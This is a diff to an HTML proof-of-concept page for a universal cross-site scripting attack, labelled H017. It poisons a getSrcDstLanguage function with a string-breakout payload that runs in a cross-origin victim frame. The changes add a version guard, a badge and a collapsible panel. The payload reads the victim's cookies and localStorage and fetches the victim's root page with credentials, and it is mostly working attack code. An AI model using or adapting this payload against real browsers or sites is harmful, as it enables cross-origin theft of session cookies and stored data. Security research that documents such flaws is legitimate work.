@@ -10,21 +10,29 @@
 <div id="st" style="margin:0 8px 8px;padding:6px;background:#ffd;font-size:13px">武装中…</div>
 <script>
 (function () {
-  // v3：底部终端式数据面板——可滑动(overflow:auto)，红条只做标记
+  // v4：徽标(穿透触摸)+可收起数据面板+防重复注入
   var PAYLOAD =
     "var NL=String.fromCharCode(10);" +
+    "if(!window.__h017){" +
+    "window.__h017=1;" +
     "document.title='H017:'+document.domain;" +
-    "var h=document.createElement('div');" +
-    "h.style.cssText='position:fixed;top:0;left:0;right:0;z-index:2147483647;background:#d00;color:#fff;font:bold 14px sans-serif;padding:6px';" +
-    "h.textContent='H017-UXSS @ '+document.domain+' (下方数据面板可上下滑动)';" +
-    "document.documentElement.appendChild(h);" +
+    "var tag=document.createElement('div');" +
+    "tag.style.cssText='position:fixed;top:2px;right:2px;z-index:2147483647;background:rgba(200,0,0,.85);color:#fff;font:bold 11px sans-serif;padding:3px 6px;border-radius:4px;pointer-events:none';" +
+    "tag.textContent='H017@'+document.domain;" +
+    "document.documentElement.appendChild(tag);" +
     "var p=document.createElement('pre');" +
-    "p.style.cssText='position:fixed;left:0;right:0;bottom:0;height:60%;margin:0;overflow:auto;z-index:2147483647;background:#111;color:#0f0;font:12px monospace;white-space:pre-wrap;word-break:break-all;padding:8px';" +
-    "p.textContent='[cookie @'+document.domain+']'+NL+(document.cookie||'(none)')+NL+NL+'[localStorage]'+NL+Object.keys(localStorage).map(function(k){return k+' = '+localStorage.getItem(k)}).join(NL)+NL+NL+'[fetch /] loading...';" +
+    "p.style.cssText='position:fixed;left:0;right:0;bottom:0;height:45%;margin:0;overflow:auto;z-index:2147483647;background:#111;color:#0f0;font:12px monospace;white-space:pre-wrap;word-break:break-all;padding:8px';" +
+    "p.textContent='[H017-UXSS @'+document.domain+']'+NL+'[cookie]'+NL+(document.cookie||'(none)')+NL+NL+'[localStorage]'+NL+Object.keys(localStorage).map(function(k){return k+' = '+localStorage.getItem(k)}).join(NL)+NL+NL+'[fetch /] loading...';" +
     "document.documentElement.appendChild(p);" +
+    "var btn=document.createElement('button');" +
+    "btn.style.cssText='position:fixed;right:0;top:40%;z-index:2147483647;background:#d00;color:#fff;font:bold 12px sans-serif;padding:10px 6px;border:0;border-radius:6px 0 0 6px';" +
+    "btn.textContent='收起';" +
+    "btn.onclick=function(){var d=p.style.display==='none';p.style.display=d?'block':'none';btn.textContent=d?'收起':'数据';};" +
+    "document.documentElement.appendChild(btn);" +
     "var fp=document.createElement('span');" +
     "p.appendChild(fp);" +
-    "fetch('/',{credentials:'include'}).then(function(r){return r.text()}).then(function(t){fp.textContent='HTTP '+t.length+' bytes'+NL+t.slice(0,800)}).catch(function(e){fp.textContent='fetchErr '+e});";
+    "fetch('/',{credentials:'include'}).then(function(r){return r.text()}).then(function(t){fp.textContent='HTTP '+t.length+' bytes'+NL+t.slice(0,800)}).catch(function(e){fp.textContent='fetchErr '+e});" +
+    "}";
   var POISON = "zh','en');" + PAYLOAD + "//";
   window.getSrcDstLanguage = function () {
     return {
@@ -37,7 +45,7 @@
     };
   };
   document.getElementById("st").textContent =
-    "v3已武装（可滑动数据面板）。iframe加载完成即触发，等B帧5-10秒。";
+    "v4已武装（徽标+可收起面板+防重复注入）。打开加?v=4。";
 })();
 </script>
 <!-- iframe A：攻击者友好帧（阳性对照）；iframe B：跨origin victim（正式证明） -->
